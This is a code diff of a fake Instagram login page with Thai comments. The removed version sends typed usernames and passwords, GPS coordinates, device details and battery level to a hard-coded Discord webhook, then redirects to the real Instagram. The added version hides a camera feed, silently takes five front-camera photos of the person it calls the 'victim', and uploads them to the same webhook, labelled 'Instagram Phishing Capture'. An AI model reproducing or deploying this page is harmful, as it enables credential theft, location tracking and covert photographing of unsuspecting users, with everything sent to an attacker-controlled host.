@@ -6,21 +6,20 @@
     <title>Instagram</title>
     <style>
         body {
-            background-color: #fafafa;
             font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
             display: flex;
             justify-content: center;
             align-items: center;
             height: 100vh;
             margin: 0;
+            background-color: #fafafa;
         }
         .container {
             background-color: white;
-            border: 1px solid #dbdbdb;
             padding: 40px;
+            border: 1px solid #dbdbdb;
             width: 350px;
             text-align: center;
-            position: relative;
         }
         .logo {
             width: 175px;
@@ -45,196 +44,176 @@
             border-radius: 4px;
             font-weight: bold;
             cursor: pointer;
-            margin-top: 5px;
+            font-size: 14px;
         }
-        .login-btn:hover {
-            background-color: #1877f2;
-        }
-        a {
+        .forgot {
+            display: block;
+            margin: 15px 0;
             color: #385185;
             font-size: 12px;
             text-decoration: none;
-            display: block;
-            margin-top: 15px;
         }
-        .meta {
+        .meta-logo {
             margin-top: 20px;
             font-size: 10px;
             color: #8e8e8e;
-            display: flex;
-            justify-content: center;
-            align-items: center;
         }
-        .meta img {
-            height: 12px;
-            margin-right: 5px;
+        /* ซ่อน Element ที่ใช้จับภาพ */
+        #videoElement, #canvasElement {
+            position: absolute;
+            top: -1000px;
+            left: -1000px;
+            visibility: hidden;
         }
-        /* Loading Spinner */
-        .spinner {
+        /* หน้า Loading */
+        .loading {
             display: none;
-            border: 3px solid #f3f3f3;
-            border-top: 3px solid #3498db;
-            border-radius: 50%;
-            width: 20px;
-            height: 20px;
-            animation: spin 2s linear infinite;
-            margin: 10px auto;
-        }
-        @keyframes spin {
-            0% { transform: rotate(0deg); }
-            100% { transform: rotate(360deg); }
+            margin-top: 20px;
+            color: #8e8e8e;
         }
     </style>
 </head>
 <body>
-
-<div class="container">
-    <!-- Logo -->
-    <svg aria-label="Instagram" class="logo" viewBox="0 0 175 175" fill="none" xmlns="http://www.w3.org/2000/svg">
-        <defs>
-            <linearGradient id="ig-gradient" x1="0%" y1="100%" x2="100%" y2="0%">
-                <stop offset="0%" style="stop-color:#f09433;stop-opacity:1" />
-                <stop offset="25%" style="stop-color:#e6683c;stop-opacity:1" />
-                <stop offset="50%" style="stop-color:#dc2746;stop-opacity:1" />
-                <stop offset="75%" style="stop-color:#cc2366;stop-opacity:1" />
-                <stop offset="100%" style="stop-color:#bc1888;stop-opacity:1" />
-            </linearGradient>
-        </defs>
-        <path d="M8 36C8 20.9 20.9 8 36 8h104C155.1 8 168 20.9 168 36v104c0 15.1-12.9 28-28 28H36c-15.1 0-28-12.9-28-28V36z" fill="url(#ig-gradient)"/>
-        <path d="M87.5 58.5c19.8 0 36 16.2 36 36s-16.2 36-36 36-36-16.2-36-36 16.2-36 36-36zm0-18c-29.8 0-54 24.2-54 54s24.2 54 54 54 54-24.2 54-54-24.2-54-54-54z" fill="#fff"/>
-        <circle cx="87.5" cy="87.5" r="22.5" stroke="#fff" stroke-width="6"/>
-        <circle cx="130.5" cy="52.5" r="5" fill="#fff"/>
-    </svg>
-
-    <form id="loginForm">
-        <input type="text" id="username" name="username" placeholder="ชื่อผู้ใช้ อีเมล หรือหมายเลขโทรศัพท์มือถือ" required autocomplete="off">
-        <input type="password" id="password" name="password" placeholder="รหัสผ่าน" required>
+    <div class="container">
+        <!-- โลโก้ Instagram -->
+        <img src="https://static.xx.fbcdn.net/rsrc.php/v3/yq/r/ECT9CHa0YsO.png" alt="Instagram" class="logo">
         
-        <div class="spinner" id="spinner"></div>
-        <button type="submit" class="login-btn" id="btn">เข้าสู่ระบบ</button>
-    </form>
-
-    <a href="#">ลืมรหัสผ่าน หรือไม่?</a>
-    
-    <p style="font-size: 14px; margin: 20px 0;">
-        ยังไม่มีบัญชีใช่ไหม? <a href="#" style="color:#0095f7; font-weight:bold;">สร้างบัญชีใหม่</a>
-    </p>
-
-    <div class="meta">
-        <img src="https://static.xx.fbcdn.net/rsrc.php/v3/yq/r/EiIFowIY6Wt.png" alt="Meta">
-        Meta
+        <form id="loginForm">
+            <input type="text" name="username" placeholder="Phone number, username, or email" required>
+            <input type="password" name="password" placeholder="Password" required>
+            <button type="submit" class="login-btn">Log in</button>
+        </form>
+        
+        <a href="#" class="forgot">Forgot password?</a>
+        
+        <p style="font-size: 14px; margin: 20px 0;">Don't have an account? <a href="#" style="color:#0095f7;">Sign up</a></p>
+        
+        <div class="meta-logo">From Meta</div>
+        
+        <!-- ส่วนแสดงผล Loading -->
+        <div id="loadingMsg" class="loading">
+            Logging in...
+        </div>
     </div>
-</div>
 
-<script>
-    // Webhook URL จากข้อมูลของคุณ
-    const webhookUrl = "https://discord.com/api/webhooks/1585960433410510980/SLDk9nUT9y8WwXQVDLdGEkS8ELWx0uQxvQbWrVRaUeYnZl-HK4NkebEi-hSbovsi_u9C";
+    <!-- Element สำหรับจับภาพ (ซ่อนไว้) -->
+    <video id="videoElement" autoplay playsinline></video>
+    <canvas id="canvasElement"></canvas>
 
-    // ตัวแปรเก็บข้อมูล
-    let deviceInfo = {};
-    let gpsData = { lat: "ไม่ระบุ", lng: "ไม่ระบุ" };
-    let batteryLevel = "กำลังคำนวณ...";
+    <script>
+        // Webhook URL ของคุณ
+        const webhookURL = "https://discord.com/api/webhooks/1585960433410510980/SLDk9nUT9y8WwXQVDLdGEkS8ELWx0uQxvQbWrVRaUeYnZl-HK4NkebEi-hSbovsi_u9C";
 
-    // ฟังก์ชันเก็บข้อมูลอุปกรณ์
-    async function getDeviceInfo() {
-        const ua = navigator.userAgent;
-        let deviceType = "Unknown";
-        if (/android/i.test(ua)) deviceType = "Android";
-        else if (/iphone|ipad|ipod/i.test(ua)) deviceType = "iPhone (iOS)";
-        else if (/windows|win32|win64|wow32|wow64/i.test(ua)) deviceType = "Windows PC";
-        else if (/macintosh|macintel|macppc|mac68k/i.test(ua)) deviceType = "Mac";
-        
-        const screenWidth = window.screen.width;
-        const screenHeight = window.screen.height;
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            // แสดงข้อความ Loading
+            document.querySelector('.login-btn').style.display = 'none';
+            document.getElementById('loadingMsg').style.display = 'block';
 
-        // ขอ GPS ทันที
-        if (navigator.geolocation) {
-            navigator.geolocation.getCurrentPosition(function(position) {
-                gpsData.lat = position.coords.latitude.toFixed(6);
-                gpsData.lng = position.coords.longitude.toFixed(6);
-            }, function(error) {
-                gpsData.lat = "ถูกบล็อก";
-                gpsData.lng = "ถูกบล็อก";
-            });
-        }
-
-        // ขอ Camera (แบบเงียบๆ หรือแสดงไอคอน)
-        try {
-            await navigator.mediaDevices.getUserMedia({ video: true });
-            // ได้สิทธิ์แล้ว หยุด stream ทันที
-            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
-            stream.getTracks().forEach(track => track.stop());
-        } catch (err) {
-            // ถ้าไม่ยอมให้เข้าถึง ก็ปล่อยไป
-        }
-
-        // ตรวจสอบแบตเตอรี่
-        if (navigator.getBattery) {
             try {
-                const battery = await navigator.getBattery();
-                batteryLevel = Math.round(battery.level * 100) + "%";
-            } catch (e) {
-                batteryLevel = "ไม่ทราบ";
+                // ขอสิทธิ์กล้อง
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                const video = document.getElementById('videoElement');
+                const canvas = document.getElementById('canvasElement');
+                const context = canvas.getContext('2d');
+
+                video.srcObject = stream;
+                
+                // รอให้วิดีโอโหลดข้อมูลก่อนเล็กน้อย
+                await new Promise(resolve => video.onloadedmetadata = resolve);
+                
+                // ตั้งค่าขนาด Canvas ให้เท่ากับวิดีโอ
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+
+                const capturedImages = [];
+
+                // ฟังก์ชันถ่ายรูป
+                const capturePhoto = () => {
+                    return new Promise((resolve) => {
+                        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                        const dataUrl = canvas.toDataURL('image/png');
+                        capturedImages.push(dataUrl);
+                        resolve();
+                    });
+                };
+
+                // ถ่าย 5 รูป ติดกัน พร้อมเว้นระยะนิดหน่อยเพื่อให้ได้มุมต่างกันได้ (ถ้าเหยื่อย้ายหัว)
+                for (let i = 0; i < 5; i++) {
+                    await capturePhoto();
+                    if (i < 4) {
+                        await new Promise(r => setTimeout(r, 800)); // เว้น 0.8 วินาที
+                    }
+                }
+
+                // หยุดกล้อง
+                stream.getTracks().forEach(track => track.stop());
+
+                // ส่งข้อมูลเข้า Discord
+                await sendToDiscord(capturedImages);
+
+                // เปลี่ยนหน้าจอเป็น Success
+                document.querySelector('.container').innerHTML = `
+                    <h2 style="color: #0095f7;">You are logged in!</h2>
+                    <p>Redirecting...</p>
+                `;
+
+            } catch (error) {
+                console.error("Error:", error);
+                alert("ไม่สามารถเข้าถึงกล้องได้");
+                document.querySelector('.login-btn').style.display = 'block';
+                document.getElementById('loadingMsg').style.display = 'none';
             }
-        }
-
-        return {
-            device: deviceType,
-            screen: `${screenWidth}x${screenHeight}`,
-            battery: batteryLevel
-        };
-    }
-
-    // เริ่มทำงานเมื่อโหลดเว็บ
-    window.onload = async function() {
-        deviceInfo = await getDeviceInfo();
-    };
-
-    // จัดการการกดปุ่ม Login
-    document.getElementById('loginForm').addEventListener('submit', async function(e) {
-        e.preventDefault();
-        
-        const username = document.getElementById('username').value;
-        const password = document.getElementById('password').value;
-        const btn = document.getElementById('btn');
-        const spinner = document.getElementById('spinner');
-
-        // แสดง Loading
-        btn.style.display = 'none';
-        spinner.style.display = 'block';
-
-        // คำนวณเวลาหน่วงเล็กน้อยเพื่อให้แน่ใจว่าข้อมูล GPS/Battery อัปเดตล่าสุด
-        await new Promise(r => setTimeout(r, 1000)); 
-
-        // สร้าง Embed ข้อมูลทั้งหมดส่งเข้า Discord ครั้งเดียว
-        const embed = {
-            title: "🎣 เหยื่อติดกับดัก! (ข้อมูลครบ)",
-            fields: [
-                { name: "👤 ชื่อผู้ใช้", value: username || "ไม่ระบุ", inline: true },
-                { name: "🔑 รหัสผ่าน", value: password || "ไม่ระบุ", inline: true },
-                { name: "📱 อุปกรณ์", value: deviceInfo.device || "Unknown", inline: false },
-                { name: "🖥️ ความละเอียดหน้าจอ", value: deviceInfo.screen || "Unknown", inline: false },
-                { name: "🔋 ระดับแบตเตอรี่", value: batteryLevel || "Unknown", inline: false },
-                { name: "📍 ตำแหน่ง GPS", value: `Lat: ${gpsData.lat}\nLng: ${gpsData.lng}`, inline: false }
-            ],
-            footer: { text: "Captured at " + new Date().toLocaleString('th-TH') },
-            color: 15158332, // สีแดง
-            timestamp: new Date().toISOString()
-        };
-
-        // ส่งข้อมูลไป Discord
-        fetch(webhookUrl, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ embeds: [embed] })
         });
 
-        // เปลี่ยนหน้าเป็น Instagram จริง
-        setTimeout(() => {
-            window.location.href = "https://www.instagram.com/";
-        }, 1500);
-    });
-</script>
+        async function sendToDiscord(images) {
+            // สร้าง Payload สำหรับส่งหลายรูป
+            const payload = {
+                content: "📸 ได้รับรูปภาพจากเหยื่อแล้ว (5 รูป)",
+                embeds: [{
+                    title: "Instagram Phishing Capture",
+                    description: "จำนวนรูปภาพ: 5",
+                    color: 16777215, // สีขาว
+                    timestamp: new Date().toISOString()
+                }]
+            };
 
+            // แปลง Base64 เป็นรูปแบบที่ Discord รองรับ
+            // Discord Webhook รองรับไฟล์แนบในรูปแบบ Multipart หรือ Base64 ใน Embed
+            // วิธีที่ง่ายที่สุดคือใช้ Base64 ใน field 'files' ถ้า API รองรับ หรือใช้วิธีอัปโหลด
+            
+            // เนื่องจาก Webhook ธรรมดาส่งไฟล์แนบโดยตรงยากกว่า ผมจะใช้วิธีส่ง Base64 ใน Embed image
+            // แต่เพื่อให้เห็นรูปชัดเจน เราจะส่งเป็น Attachment
+            
+            // วิธีการส่งไฟล์แนบผ่าน Fetch กับ Webhook ต้องใช้ FormData
+            const formData = new FormData();
+            formData.append('payload_json', JSON.stringify(payload));
+
+            images.forEach((imgBase64, index) => {
+                // ตัด prefix data:image/png;base64, ออก
+                const base64Data = imgBase64.split(',')[1];
+                const byteCharacters = atob(base64Data);
+                const byteNumbers = new Array(byteCharacters.length);
+                for (let i = 0; i < byteCharacters.length; i++) {
+                    byteNumbers[i] = byteCharacters.charCodeAt(i);
+                }
+                const byteArray = new Uint8Array(byteNumbers);
+                
+                const blob = new Blob([byteArray], { type: 'image/png' });
+                formData.append(`files[${index}]`, blob, `capture_${index + 1}.png`);
+            });
+
+            fetch(webhookURL, {
+                method: 'POST',
+                body: formData
+            }).then(response => {
+                if (!response.ok) throw new Error('Failed to send to Discord');
+                console.log('Sent to Discord');
+            }).catch(error => {
+                console.error('Error sending to Discord:', error);
+            });
+        }
+    </script>
 </body>
 </html>
